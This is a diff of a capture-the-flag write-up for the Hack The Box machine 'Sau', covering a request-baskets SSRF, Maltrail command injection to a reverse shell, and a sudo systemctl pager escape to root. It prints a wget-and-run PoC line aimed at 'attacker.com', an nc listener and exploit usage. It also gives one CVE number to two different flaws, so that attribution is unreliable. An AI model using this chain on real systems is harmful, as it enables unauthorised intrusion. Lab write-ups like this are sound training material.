@@ -10,82 +10,105 @@ os: Linux
 cover: /assets/img/htb-sau-writeups/00-machine-card.png
 ---
 
-**Machine:** [Sau](https://app.hackthebox.com/machines/Sau)
+Author : https://profile.hackthebox.com/profile/019c56c9-a8f8-721d-ad7b-fd7b3dd2f9de?utm_medium=copy_url
+
+Machine_Url : https://app.hackthebox.com/machines/Sau
 
 ![Sau machine card](/assets/img/htb-sau-writeups/00-machine-card.png)
 
-## Summary
-
-Sau exposes a `request-baskets` v1.2.1 service on port 55555, vulnerable to an SSRF (CVE-2023-27163). Using that SSRF to reach the normally filtered port 80 reveals a Maltrail v0.53 instance, vulnerable to an unauthenticated OS command injection in its `username` parameter, which gives a reverse shell as `puma`. A sudo rule lets `puma` run `systemctl status trail.service` as root; combined with an outdated systemd (245), this lets us escape through the `less` pager and get a root shell.
-
-## Enumeration
-
-Once we have the target IP, we start with an nmap scan:
-
-```bash
-nmap -sCV $ip -oN Sau-scan
-```
+once we have the target ip we can start the nmap scan :
 
 ![Nmap scan](/assets/img/htb-sau-writeups/01-nmap.png)
 
-What we have:
+what we have :
 
-- a Linux host
-- port 22: OpenSSH 8.2p1 Ubuntu 4ubuntu0.7 (Ubuntu Linux; protocol 2.0)
-- port 55555: a Golang HTTP server
-- port 80: **filtered**
+- we are on a linux host
+- the 22 port that run the OpenSSH 8.2p1 Ubuntu 4ubuntu0.7 (Ubuntu Linux; protocol 2.0)
+- the 55555 that run a golang HTTP server
+- the 80 port who is filtered
 
-The service to inspect first is on port 55555. The front end looks like this:
+the target service to first inspect for me is on the 55555 port so let's dive in :
+
+the front end server is something like this
 
 ![Request Baskets front end](/assets/img/htb-sau-writeups/02-request-baskets.png)
 
-The footer identifies **request-baskets, version 1.2.1**. Looking for CVEs affecting this version leads to [CVE-2023-27163](https://github.com/entr0pie/CVE-2023-27163).
+the service that running : request-baskets | Version: 1.2.1 so let's search for potential CVE that affect the target version :
 
-A nuclei scan is run first for confirmation:
+i found this CVE https://github.com/entr0pie/CVE-2023-27163
+
+let's run nuclei for affirmation :
 
 ![Nuclei scan](/assets/img/htb-sau-writeups/03-nuclei.png)
 
-Nuclei doesn't flag anything useful here, so the CVE is exploited manually following the public PoC.
+nuclei found nothing but let's try to exploit that CVE manually, the POC is here : https://github.com/entr0pie/CVE-2023-27163/blob/main/CVE-2023-27163.sh
 
-## Foothold
+the CVE description :
 
-### SSRF in request-baskets (CVE-2023-27163)
+Request-baskets is a web application built to collect and register requests on a specific route, so called basket. When creating it, the user can specify another server to forward the request. The issue here is that the user can specify unintended services, such as network-closed applications.
 
-Request-baskets is a web app built to collect and inspect HTTP requests on a dedicated route called a *basket*. When creating a basket, the user can set a forward URL, and the service does not restrict that target — so a basket can be pointed at a service that is only reachable from localhost, such as the filtered port 80 on this box.
+For example: let's suppose that the server hosts Request-baskets (port 55555) and a Flask web server on port 8000. The Flask is also configured to only interact with localhost. By creating a basket which forwards to `http://localhost:8000`, the attacker can access the before restricted Flask web server.
 
-Since nmap showed port 80 as filtered (likely a firewall rule restricting it to localhost), a basket forwarding to `http://127.0.0.1:80` is used to reach it through the public port 55555:
+we noticed with the nmap scan that the 80 port was filtered, that state can be due to a firewall restriction or something like that so let's try to access the 80 port with that vuln :
 
-![SSRF PoC output](/assets/img/htb-sau-writeups/04-ssrf-poc.png)
+```bash
+wget https://raw.githubusercontent.com/entr0pie/CVE-2023-27163/main/CVE-2023-27163.sh
+bash ./CVE-2023-27163.sh https://rbaskets.in/ http://attacker.com/
+```
 
-Browsing the forwarded basket path now reaches the internal web service:
+![SSRF exploit result](/assets/img/htb-sau-writeups/04-ssrf-poc.png)
+
+on the target url I have this :
 
 ![Maltrail login exposed via SSRF](/assets/img/htb-sau-writeups/05-maltrail-login.png)
 
-The service identified is **Maltrail v0.53**, a traffic-detection / network-security monitoring tool.
+on the target url we have a service that run called Maltrail on version 0.53 i think it's a SIEM or something like that
 
-### Unauthenticated RCE in Maltrail (CVE-2023-27163 — Maltrail < 0.54)
+some research on the target version exposes this CVE : CVE-2023-27163, which is an unauthenticated command-injection vulnerability, it can allow remote command execution with the privileges of the Maltrail process on the target host
 
-Maltrail's login page doesn't sanitize the `username` parameter before logging it. The server passes the attacker-controlled value to `subprocess.check_output()` to log failed login attempts, and since a semicolon in shell scripting separates commands, injecting `; <command>` in the username field runs arbitrary commands as the Maltrail process.
+the POC can be found here : https://github.com/spookier/Maltrail-v0.53-Exploit
 
-A public PoC script ([Maltrail-v0.53-Exploit](https://github.com/spookier/Maltrail-v0.53-Exploit)) automates this: it takes a listening IP/port and the target URL, builds a malicious username containing a reverse shell one-liner, and submits the login form.
+## Vulnerability Explanation
 
-A listener is started first:
+In this specific case, the `username` parameter of the login page doesn't properly sanitize the input, allowing an attacker to inject OS commands
+
+The service uses the `subprocess.check_output()` function to execute a shell command that logs the username provided by the user. If an attacker provides a specially crafted username, they can inject arbitrary shell commands that will be executed on the server
+
+In shell scripting, the semicolon `;` is used to separate multiple commands. So, when the attacker provides a username that includes a semicolon, followed by a shell command, the shell treats everything after the semicolon as a separate command. Basically, everything after `;` will run anyway.
+
+## Usage
+
+The script requires three arguments: the IP address where the reverse shell should connect back to (listening IP), the port number on which the reverse shell should connect (listening port) and the URL of the target system
+
+> Script requires curl to be installed
+
+```bash
+python3 exploit.py [listening_IP] [listening_PORT] [target_URL]
+```
+
+For example:
+
+```bash
+python3 exploit.py 1.2.3.4 1337 http://example.com
+```
+
+but before starting the exploit we need to start a listener on the attacker machine :
 
 ```bash
 nc -lvnp 4444
 ```
 
-Then the exploit is run against the SSRF-exposed Maltrail login path:
+once done we can run the exploit :
 
 ![Running the exploit](/assets/img/htb-sau-writeups/06-exploit-run.png)
 
-And the shell lands:
+we have the shell
 
 ![Reverse shell received](/assets/img/htb-sau-writeups/07-reverse-shell.png)
 
-### Shell stabilization
+now let's stabilize the shell we have
 
-The available Python interpreter is checked:
+before we need to know what version of python is on the target system with
 
 ```bash
 which python
@@ -95,7 +118,7 @@ which python3
 
 ![Checking for python3](/assets/img/htb-sau-writeups/08-which-python.png)
 
-`python3` is available, so a pty is spawned:
+we have python3 on the host now the command will be
 
 ```bash
 python3 -c "import pty ; pty.spawn('/bin/bash')"
@@ -103,19 +126,15 @@ python3 -c "import pty ; pty.spawn('/bin/bash')"
 
 ![Spawning a pty](/assets/img/htb-sau-writeups/09-pty-spawn.png)
 
-This lands a shell as user **puma**. To finish stabilizing it, `Ctrl+Z` is pressed to background the listener, then:
+we've connected as user puma on the target system
 
-```bash
-stty raw -echo; fg
-```
+but the stabilization is not finished yet, now we need to hit the `Ctrl + Z` key and after that run `stty raw -echo; fg`
 
 ![Stabilized shell](/assets/img/htb-sau-writeups/10-stty-raw.png)
 
-The shell is now fully interactive, and `user.txt` is readable from `/home/puma`.
+now we have a stable shell
 
-## Privilege Escalation
-
-Checking which accounts have a real shell:
+let's found that which user have a shell access to the host
 
 ```bash
 grep bash /etc/passwd
@@ -123,65 +142,52 @@ grep bash /etc/passwd
 
 ![Accounts with a bash shell](/assets/img/htb-sau-writeups/11-passwd-bash.png)
 
-Only `root` and `puma` have shell access, confirming `puma` is the only foothold user. Listing `/home/puma`:
+it's only the root user and our current user puma who have shell access on the host, now let's elevate our privileges to root :
+
+we will for that investigate the sensible file for all the service we exploited
 
 ![Home directory of puma](/assets/img/htb-sau-writeups/12-home-puma.png)
 
-Reviewing Maltrail's configuration, since that was the exploited service:
+for the maltrail i've found :
 
-```bash
-cat /opt/maltrail/maltrail.conf
-```
+- two users admin and local who have the same hash, which is changeme!
+
+the root account with that password doesn't work
 
 ![Maltrail configuration](/assets/img/htb-sau-writeups/13-maltrail-conf.png)
 
-Two accounts (`admin` and `local`) share the same hash, which corresponds to the known default `changeme!` password — but it doesn't help escalate locally (no matching system user), and trying it for `root` fails:
-
 ![su root with changeme fails](/assets/img/htb-sau-writeups/14-su-root-fail.png)
 
-### sudo rights
-
-```bash
-sudo -l
-```
+let's check for local permissions
 
 ![sudo -l output](/assets/img/htb-sau-writeups/15-sudo-l.png)
 
-`puma` can run `/usr/bin/systemctl status trail.service` as root, with no password required.
+our user has the permission to use the root privileges without providing a password on the `/usr/bin/systemctl status` command on the trail.service
 
-Searching the filesystem for `trail.service` doesn't surface anything directly useful to tamper with, but `systemctl status` itself is a known escalation vector when paired with an outdated `systemd`/`less`:
+let's find the target file and see our permission on it
 
 ```bash
-systemctl --version
+find / -name 'trail.service' -type f 2>/dev/null
 ```
+
+we don't have any useful permissions on the file so nothing useful there (I was planning to inject some things in it if we had something useful on it)
+
+but i found that
+
+## systemctl status vulnerability
+
+A systemd vulnerability in versions before 247 could allow a local user to gain root privileges when `systemctl status` was permitted through certain sudo rules. The risk comes from the `less` pager: under some conditions, it could launch other programs with the elevated privileges of `systemctl`.
+
+### When the issue can occur
+
+- The machine runs an affected systemd version before 247.
+- A sudo configuration allows a user to run `systemctl status`.
+- The status output is long enough to open in `less`; the pager may then run with root privileges.
 
 ![Vulnerable systemd version](/assets/img/htb-sau-writeups/16-systemd-version.png)
 
-### systemctl status / less pager escape (GTFOBins)
-
-A `systemd` version before 247 can let a sudo-permitted `systemctl status` command launch `less` as a pager when the output is long enough to require paging. Once inside `less` with root privileges, a shell can be spawned from the pager itself:
-
-```bash
-sudo /usr/bin/systemctl status trail.service
-```
-
-Then, inside the pager:
-
-```
-!bash
-```
+our systemd version (245) is vulnerable to this, we've found our root privilege-escalation process
 
 ![Root shell obtained](/assets/img/htb-sau-writeups/17-root-shell.png)
 
-`id` confirms `uid=0(root) gid=0(root) groups=0(root)` — root access obtained, and `root.txt` is readable from `/root`.
-
-## Flags
-
-- User: `HTB{REDACTED}`
-- Root: `HTB{REDACTED}`
-
-## Takeaways
-
-- **SSRF via forwarding services** (request-baskets) can be used to pivot into services that are only meant to be reachable from localhost — network segmentation by firewall alone isn't enough if a forwarding proxy sits on the edge.
-- **Unsanitized input passed to a shell** (Maltrail logging a raw username through `subprocess.check_output()`) is a classic unauthenticated RCE pattern; any user-controlled value reaching a shell call must be strictly validated or passed as an argument list, never string-interpolated.
-- **Sudo rules around `systemctl status`** are not as harmless as they look: an outdated systemd/less combination turns a "read-only" status command into a full privilege escalation path (GTFOBins-documented). Keeping systemd patched and restricting sudo to specific unit names/flags reduces this risk.
+we are root !!!!!!!
